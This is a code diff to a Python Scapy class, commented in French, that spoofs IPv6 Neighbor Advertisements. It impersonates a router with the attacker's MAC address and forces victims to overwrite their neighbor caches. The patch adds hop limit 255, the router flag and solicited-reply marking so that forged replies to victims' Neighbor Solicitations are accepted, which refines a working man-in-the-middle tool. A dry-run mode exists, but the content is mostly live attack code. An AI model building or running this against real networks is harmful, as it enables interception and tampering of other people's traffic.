@@ -74,20 +74,20 @@ class AttaqueNASpoof:
 
     # construction du paquet falsifié 
 
-    def _construire_na(self, dst_ip, dst_mac):
+    def _construire_na(self, dst_ip, dst_mac, sollicite=False):
         """NA falsifié : tgt = l'adresse qu'on usurpe (le routeur),
         option Dst-LL-Addr = notre MAC à nous (l'attaquant).
         override=1 (O=1) force la victime à écraser l'entrée existante
         même si elle pense déjà connaître la bonne adresse.
         """
         eth = Ether(src=self.mac_attaquant, dst=dst_mac)
-        ip6 = IPv6(src=self.routeur_ip, dst=dst_ip)
-        na = ICMPv6ND_NA(tgt=self.routeur_ip, R=0, S=0, O=1)
+        ip6 = IPv6(src=self.routeur_ip, dst=dst_ip, hlim=255)
+        na = ICMPv6ND_NA(tgt=self.routeur_ip, R=1, S=int(sollicite), O=1)
         opt = ICMPv6NDOptDstLLAddr(lladdr=self.mac_attaquant) #Neighbor Advertisement : « c'est moi » (O=1 force l'écrasement du cache)
         return eth / ip6 / na / opt
 
-    def _envoyer_na(self, dst_ip, dst_mac):
-        pkt = self._construire_na(dst_ip, dst_mac)
+    def _envoyer_na(self, dst_ip, dst_mac, sollicite=False):
+        pkt = self._construire_na(dst_ip, dst_mac, sollicite=sollicite)
         if self.dry_run:
             print(f"[DRY-RUN] NA falsifié qui serait envoyé à {dst_ip} ({dst_mac})")
         else:
@@ -106,7 +106,7 @@ class AttaqueNASpoof:
         victime_mac = pkt[Ether].src
         victime_src_ip = pkt[IPv6].src
         print(f"[NS] {victime_src_ip} ({victime_mac}) demande qui est {self.routeur_ip} -> on répond")
-        self._envoyer_na(victime_src_ip, victime_mac)
+        self._envoyer_na(victime_src_ip, victime_mac, sollicite=True)
 
     def _ecouter_ns(self):
         """Thread 1 : répond à chaque NS en temps réel."""
